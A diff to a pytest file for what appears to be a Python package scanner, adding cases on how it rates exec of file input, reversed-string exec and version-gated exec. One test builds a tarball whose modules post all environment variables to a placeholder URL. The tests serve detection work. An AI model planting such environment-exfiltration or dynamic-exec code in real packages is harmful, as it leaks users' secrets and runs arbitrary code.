@@ -1,5 +1,7 @@
 """Behaviour followed across calls, modules, variables and files. Nothing is run."""
 
+import io
+import tarfile
 from dataclasses import asdict
 
 import pytest
@@ -341,6 +343,12 @@ def test_hidden_process_calls_are_resolved(code):
         "import os\nvars(os)[input()]('demo')",
         "exec(open('/etc/x').read())",
         "eval(input())",
+        # Text from a file or a whole line can be any code, whatever is around it.
+        "names = ', '.join(open('x').read().split())\nexec(f'class C:\\n    x = {names}\\n')",
+        "exec('import os\\n' + open('x').read())",
+        "exec('def f(a):\\n    return ' + open('x').read())",
+        "import a\nexec(f'import os\\n{a.b}\\n')",
+        "import a\nexec('import os\\n%(x)s\\n' % {'x': a.b})",
     ],
 )
 def test_unresolved_targets_at_import_need_review(code):
@@ -358,8 +366,12 @@ def test_unresolved_targets_at_import_need_review(code):
         "import math\nfor n in dir(math):\n    globals()[n] = getattr(math, n)",
         "class A:\n    def go(self, n):\n        return getattr(self, 'do_' + n)()\n    def do_a(self):\n        pass\nA().go(open('x').read())",
         "T = 'def f({args}):\\n    return {args}\\n'\nexec(T.format(args='a, b'))",
-        "names = ', '.join(open('x').read().split())\nexec(f'class C:\\n    x = {names}\\n')",
         "import re\nX = re.compile('a' + 'b')",
+        # Generated functions: names, signatures and quoted text in fixed code.
+        'import a, textwrap\nexec(textwrap.dedent(f"""\n    def f{a.sig}:\n        return {a.name}({\', \'.join(a.names)})\n    """))',
+        "import a\nexec('def %(n)s(*a):\\n    %(d)r\\n    %(x)s\\n    return 1\\n' % {'n': a.n, 'd': a.d, 'x': ''})",
+        "import sys\nPY2 = sys.version_info[0] == 2\nif PY2:\n    exec('exec x in y')",
+        "import sys\nif sys.version_info < (3, 0):\n    exec('exec x in y')",
         "import base64\nICON = base64.b64decode('AAAA')",
         "import os\nDEBUG = os.environ.get('DEBUG')",
         "x = bytes(i ^ 3 for i in range(10))",
@@ -370,6 +382,22 @@ def test_unresolved_targets_at_import_need_review(code):
 )
 def test_ordinary_import_code(code):
     assert level(one(code)) == "low"
+
+
+def test_only_the_python_version_decides_a_branch():
+    for test in ("PY2 = f()", "PY2 = sys.version_info[0] == 2\nPY2 = f()"):
+        code = f"import sys\n{test}\nif PY2:\n    exec(open('x').read())"
+        assert level(one(code)) == "medium"
+    for test in ("sys.version_info >= (3, 13)", "sys.version_info[0] == 3"):
+        code = f"import sys\nif {test}:\n    exec(open('x').read())"
+        assert level(one(code)) == "medium"
+
+
+def test_reversing_hides_text_and_not_lists_of_objects():
+    joined = "exec('\\n'.join(x[0] for x in [(k, 1) for k in reversed({})]))"
+    checks = {f.check for f in flow(one("import a\n" + joined.format("a.b.__mro__")))}
+    assert "decoded_execution" not in checks
+    assert level(one("exec(''.join(reversed(')1(tnirp')))")) == "high"
 
 
 # Bounds
@@ -641,3 +669,27 @@ def test_a_mistake_in_one_root_keeps_the_other_evidence(monkeypatch):
     found = {f.check: f.reason for f in flow(files)}
     assert "a/__init__.py (KeyError)" in found["incomplete"]
     assert "import_execution" in found
+
+
+def test_many_harmless_hits_do_not_hide_a_serious_one(tmp_path):
+    from pipsentry.static_analysis.analyzer import MAX_EXAMPLES, analyze_tar
+
+    waits = (
+        "import os, requests\ndef f():\n"
+        + "    requests.post(U, json=dict(os.environ))\n" * (MAX_EXAMPLES + 5)
+    )
+    runs = "import os, requests\nrequests.post(U, json=dict(os.environ))\n"
+    path = tmp_path / "demo-1.0.tar.gz"
+    with tarfile.open(path, "w:gz") as archive:
+        for name, text in {
+            "a.py": waits,
+            "b.py": runs,
+            "__init__.py": "from . import a, b",
+        }.items():
+            member = tarfile.TarInfo(f"demo-1.0/demo/{name}")
+            member.size = len(text)
+            archive.addfile(member, io.BytesIO(text.encode()))
+    found = [f for f in analyze_tar(path) if f.check == "environment_transfer"]
+    assert "high" in {f.severity for f in found}
+    assert {f.severity for f in found if f.file.endswith("/a.py")} == {"low"}
+    assert all(f.severity == "low" for f in found if "more similar" in f.reason)
